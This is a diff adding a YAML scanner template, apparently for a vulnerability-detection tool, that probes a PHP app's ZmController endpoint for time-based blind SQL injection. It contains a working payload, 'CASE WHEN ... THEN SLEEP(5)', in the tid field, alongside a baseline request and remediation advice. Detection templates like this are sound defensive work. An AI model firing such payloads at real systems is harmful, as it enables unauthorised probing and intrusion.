@@ -1,0 +1,81 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1618
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /app/zm/leibiao
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      Cookie: PHPSESSID=q7pp0d3p3f5ileeqhnf8v5lnt1
+    PostData: tid=(CASE WHEN (3711=3711) THEN 0 ELSE 3711 END)
+    AdditionalParams: ""
+    Remark: 基线步骤：延时表达式替换为 0，测量响应耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /app/zm/leibiao
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      Cookie: PHPSESSID=q7pp0d3p3f5ileeqhnf8v5lnt1
+    PostData: tid=(CASE WHEN (3711=3711) THEN SLEEP(5) ELSE 3711 END)
+    AdditionalParams: ""
+    Remark: 注入步骤：拼接延时载荷（仅延时探测，不取数）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 知识付费纯净发卡小程序系统存在前台ZmController存在SQL注入漏洞
+    Description: |-
+      基线时间盲注：第 1 步将延时表达式替换为 0 作基线；第 2 步注入 MySQL SLEEP 延时 5 秒；注入趟耗时 ≥ 基线 + 4000ms 即判定。基线同趟实测，只做延时探测不取数。
+      后端不支持该延时函数、接口需鉴权或网络抖动过大时漏报/偶发误判，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: '"域名/skdjfdf"'
+  en:
+    Name: ZmControllerSQL SQL Injection (Time-based Blind)
+    Description: |-
+      Baseline time-based blind: step 1 replaces the delay expression with 0 as baseline; step 2 injects MySQL SLEEP delay of 5 s; >= baseline + 4000 ms confirms it. Delay probing only.
+      Misses when the backend lacks the delay function or the endpoint requires authentication; verify after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: ZmControllerSQL
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
